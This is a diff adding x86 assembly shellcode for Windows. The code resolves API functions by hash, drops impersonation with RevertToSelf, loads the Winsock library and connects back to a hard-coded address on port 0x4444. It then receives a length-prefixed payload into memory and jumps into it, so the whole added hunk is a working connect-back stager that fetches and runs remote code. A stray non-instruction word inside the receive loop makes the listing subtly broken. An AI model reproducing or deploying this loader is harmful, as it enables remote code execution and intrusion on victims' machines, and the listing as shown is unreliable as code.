@@ -69,7 +69,7 @@ getmsvcrtfunctions:
     call *VIRTUALPROTECT-geteip(%ebx)
     movl FREE-geteip(%ebx),%edx
     movl $0xc3c3c3c3,(%edx)
-    
+
     movl $NUMBEROFADVAPI32FUNCTIONS,%ecx
     lea ADVAPI32HASHESTABLE-geteip(%ebx),%esi
     lea ADVAPI32FUNCTIONSTABLE-geteip(%ebx),%edi
@@ -82,3 +82,141 @@ getadvapi32functions:
     addl $4,%edi
     loop getadvapi32functions
     call *REVERTTOSELF-geteip(%ebx)
+    pushl $2048
+    lea BUF-geteip(%ebx),%eax
+    pushl %eax
+    call *GETSYSTEMDIRECTORYA-geteip(%ebx)
+    lea BUF-geteip(%ebx),%eax
+findendofsystemroot:
+    cmpb $0,(%eax)
+    je foundendofsystemroot
+    inc %eax
+    jmp findendofsystemroot
+    foundendofsystemroot:
+    lea WS2_32DLL-geteip(%ebx),%esi
+strcpyintobuf:
+    movb (%esi), %dl
+    movb %dl,(%eax)
+    test %dl,%dl
+    jz donewithstrcpy
+    inc %esi
+    inc %eax
+    jmp strcpyintobuf
+donewithstrcpy:
+    lea BUF-geteip(%ebx),%edx
+    pushl %edx
+    call *LOADLIBRARY-geteip(%ebx)
+    movl $NUMBEROFWS232FUNCTIONS,%ecx
+    lea WS232HASHESTABLE-geteip(%ebx),%esi
+    lea WS232FUNCTIONSTABLE-geteip(%ebx),%edi
+getws232functions:
+    pushl (%esi)
+    pushl $WS232HASH
+    call getfuncaddress
+    movl %eax,(%edi)
+    addl $4, %esi
+    addl $4, %edi
+    loop getws232functions
+    movl %esp,BUFADDR-geteip(%ebx)
+    movl BUFADDR-geteip(%ebx), %eax
+    pushl %eax
+    pushl $0x101
+    call *WSASTARTUP-geteip(%ebx)
+    pushl $6
+    pushl $1
+    pushl $2
+    call *SOCKET-geteip(%ebx)
+    movl %eax,FDSPOT-geteip(%ebx)
+    push $0x10
+    lea SockAddrSPOT-geteip(%ebx),%esi
+    pushl %esi
+    pushl %eax
+    call *CONNECT-geteip(%ebx)
+    test %eax,%eax
+    jl exitthread
+    pushl $4
+    call recvloop
+    movl BUFADDR-geteip(%ebx),%edx
+    movl (%edx),%edx
+    push %edx
+    call recvloop
+    movl BUFADDR-geteip(%ebx),%edx
+    call *%edx
+");
+    asm("
+recvloop:
+    pushl %ebp
+    movl %esp,%ebp
+    push %edx
+    push %edi
+    movl 0x8(%ebp), %edx
+    movl BUFADDR-geteip(%ebx),%edi
+    callrecvloop:
+    pushl %edx
+    pushl $0
+    pushl $1
+    pushl %edi
+    movl FDSPOT-geteip(%ebx),%eax
+    pushl %eax
+    call *RECV-geteip(%ebx)
+    connection
+    cmp $0xffffffff,%eax
+    je exitthread
+    popl %edx
+    sub %eax,%edx
+    add %eax,%edi
+    test %eax,%eax
+    je donewithrecvloop
+    test %edx,%edx
+    je donewithrecvloop
+    jmp callrecvloop
+donewithrecvloop:
+    pop %edi
+    pop %edx
+    mov %ebp, %esp
+    pop %ebp
+    ret $0x04
+hashit:
+    pushl %ebp
+    movl %esp,%ebp
+    push %ecx
+    push %ebx
+    push %edx
+    xor %ecx,%ecx
+    xor %ebx,%ebx
+    xor %edx,%edx
+    mov 8(%ebp),%eax
+    hashloop:
+    movb (%eax),%dl
+    or $0x60,%dl
+    add %edx,%ebx
+    shl $1,%ebx
+    addl 16(%ebp),%eax
+    mov (%eax),%cl
+    test %cl,%cl
+    loopnz hashloop
+    xor %eax,%eax
+    mov 12(%ebp),%ecx
+    cmp %ecx,%ebx
+    jz donehash
+    inc %eax
+    donehash:
+    pop %edx
+    pop %ebx
+    pop %ecx
+    mov %ebp,%esp
+    pop %ebp
+    ret $12
+exitthread:
+    xor %eax,%eax
+    call *%eax
+SockAddrSPOT:
+    .long 0x44440002
+    .long 0x6501a8c0
+KERNEL32HASHESTABLE:
+    .long GETSYSTEMDIRECTORYAHASH
+    .long VIRTUALPROTECTHASH
+    .long GETPROCADDRESSHASH
+    .long LOADLIBRARYAHASH
+    ");
+
